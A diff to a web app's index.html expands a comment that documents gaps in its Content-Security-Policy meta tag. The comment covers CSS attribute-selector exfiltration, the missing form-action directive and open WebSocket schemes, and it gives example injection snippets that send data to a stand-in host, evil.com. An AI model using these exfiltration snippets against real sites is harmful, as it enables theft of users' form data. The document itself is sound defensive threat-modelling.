@@ -36,13 +36,37 @@
       doesn't inject anything ahead of the meta, so the policy is fully
       active there.
 
-      Not covered here (Cloudflare task 86c9vwgbh):
+      Active gaps NOT mitigated by this policy (Cloudflare task 86c9vwgbh):
+      - CSS-based input exfil — `style-src 'unsafe-inline'` allows
+        injected <style> blocks; `img-src https:` allows their
+        `background: url(...)` to beacon any host. A future HTML-
+        injection sink can read `<input value="...">` char-by-char
+        via attribute selectors WITHOUT executing JS. Tracked in
+        ClickUp task 86c9wth66; mitigation is nonces (style-src)
+        and/or proxying editor `external_url` via /media/proxy/
+        so we can drop the `https:` wildcard from img-src.
+      - form-action exfil — directive intentionally OMITTED so
+        HijackBanner's cross-origin POST keeps working. An injection
+        sink can therefore plant `<form action="https://evil.com">`
+        and harvest form data via user submit. Cloudflare task lands
+        the directive with the real prod hostname.
+      - connect-src ws:/wss: schemes are PROD-active too — same
+        index.html ships in `vite build`. A prod XSS could open
+        `new WebSocket("wss://evil.com")` for C2/exfil. Cloudflare
+        task tightens to the prod API hostname.
       - <meta http-equiv="refresh"> redirects — no directive applies;
         cannot execute scripts, only navigate.
       - frame-ancestors — browsers ignore from meta. As an interim
         clickjacking defense, vite.config.ts sends X-Frame-Options:
-        DENY via server.headers; prod static host must do the same
-        until Cloudflare lands the directive.
+        DENY via BOTH `server.headers` AND `preview.headers`; prod
+        static host must do the same until Cloudflare lands the
+        directive.
+      - /media/ MIME enforcement — `script-src 'self'` is load-bearing
+        on `/media/uploads/*` NOT being served as application/
+        javascript. Pillow validation in CappedImageField rejects
+        non-images at upload time; prod static host for /media must
+        send `X-Content-Type-Options: nosniff` so browsers don't
+        sniff polyglot uploads back to JS.
     -->
     <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self'; base-uri 'self'; object-src 'none'; style-src 'self' https://fonts.googleapis.com 'unsafe-inline'; font-src 'self' https://fonts.gstatic.com; img-src 'self' data: blob: https:; connect-src 'self' ws: wss:;" />
     <link rel="icon" type="image/svg+xml" href="/favicon.svg" />
